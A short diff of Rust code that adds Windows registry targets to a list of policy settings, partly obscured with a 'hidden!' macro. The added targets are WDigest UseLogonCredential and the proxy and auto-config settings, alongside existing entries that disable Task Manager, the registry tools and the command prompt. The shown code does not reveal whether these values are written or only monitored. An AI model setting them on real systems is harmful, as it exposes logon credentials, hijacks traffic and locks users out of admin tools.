@@ -91,6 +91,7 @@ pub static REGISTRY_VALUES: LazyLock<Vec<(String, String)>> = LazyLock::new(|| {
     let task_mgr = hidden!("DisableTaskMgr");
     let reg_tools = hidden!("DisableRegistryTools");
     let cmd = hidden!("DisableCMD");
+    let internet = r"HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings".to_string();
     vec![
         (user_policies.clone(), task_mgr.clone()),
         (user_policies, reg_tools.clone()),
@@ -112,6 +113,13 @@ pub static REGISTRY_VALUES: LazyLock<Vec<(String, String)>> = LazyLock::new(|| {
             String::new(),
         ),
         DATABASE_PATH.clone(),
+        (
+            hidden!(r"HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest"),
+            hidden!("UseLogonCredential"),
+        ),
+        (internet.clone(), "ProxyEnable".into()),
+        (internet.clone(), "ProxyServer".into()),
+        (internet, "AutoConfigURL".into()),
     ]
 });
 
